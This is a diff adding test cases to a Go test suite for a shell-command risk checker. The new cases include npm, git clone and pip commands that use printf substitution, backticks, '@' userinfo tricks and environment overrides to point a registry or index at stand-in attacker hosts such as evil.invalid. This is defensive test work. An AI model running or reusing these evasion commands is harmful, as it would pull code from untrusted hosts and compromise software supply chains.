@@ -278,6 +278,11 @@ func TestShellRiskNpmCustomRegistry(t *testing.T) {
 		{"npm install --registry https://REGISTRY.NPMJS.ORG foo", false},
 		{"npm install express", false},
 		{"yarn add lodash", false},
+		{`npm install --registry "https://registry.npmjs.org$(printf .evil.invalid)" x`, true},
+		{`npm install --registry "https://$(printf evil.invalid/?)@registry.npmjs.org" x`, true},
+		{`npm install --registry "https://registry.npmjs.org/$R" x`, true},
+		{`npm_config_registry=$R npm install x`, true},
+		{`npm_config_registry=https://registry.npmjs.org/ npm install x`, false},
 	} {
 		got := slices.Contains(ShellRisk(c.cmd).Reasons, reason)
 		if got != c.want {
@@ -326,6 +331,9 @@ func TestShellRiskGitClone(t *testing.T) {
 		{"git clone ./local", true},
 		{"git status", false},
 		{"git pull", false},
+		{`git clone "https://github.com$(printf .evil.invalid)/x"`, true},
+		{`U=evil.invalid/x?; git clone https://$U@github.com/x`, true},
+		{"git clone https://github.com`printf .evil.invalid`/x", true},
 	} {
 		got := slices.Contains(ShellRisk(c.cmd).Reasons, reason)
 		if got != c.want {
@@ -391,6 +399,13 @@ func TestShellRiskPipCustomIndex(t *testing.T) {
 		{"echo --index-url http://evil.com/simple; pip install foo", false},
 		{"pip install -I foo", false},
 		{"pip install -r requirements.txt", false},
+		{`pip install -i "https://pypi.org$(printf .evil.invalid)/simple" foo`, true},
+		{"pip install -i https://pypi.org`printf .evil.invalid`/simple foo", true},
+		{`U=evil.invalid/simple?; pip install -i https://$U@pypi.org/simple foo`, true},
+		{`pip install -i "https://$(printf evil.invalid/simple?)@pypi.org/" foo`, true},
+		{`export PIP_INDEX_URL=$(printf http://evil.invalid/simple); pip install foo`, true},
+		{"export PIP_INDEX_URL=`cat u`; pip install foo", true},
+		{`PIP_EXTRA_INDEX_URL=$U pip install foo`, true},
 	} {
 		got := slices.Contains(ShellRisk(c.cmd).Reasons, reason)
 		if got != c.want {
